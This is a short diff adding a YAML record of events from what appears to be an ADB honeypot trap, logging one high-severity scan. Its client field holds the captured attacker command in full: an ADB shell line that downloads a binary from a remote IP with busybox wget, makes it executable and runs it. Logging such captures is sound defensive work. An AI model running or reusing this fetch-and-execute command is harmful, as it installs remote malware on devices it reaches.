@@ -1,0 +1,7 @@
+events:
+  - kind: scan
+    trap: adb-p281
+    severity: high
+    connections: 1
+    client: "shell:cd /data/local/tmp; busybox wget http://198.51.100.9/adbs; chmod 777 adbs; ./adbs"   # full command, URL included
+passwords_stored: false
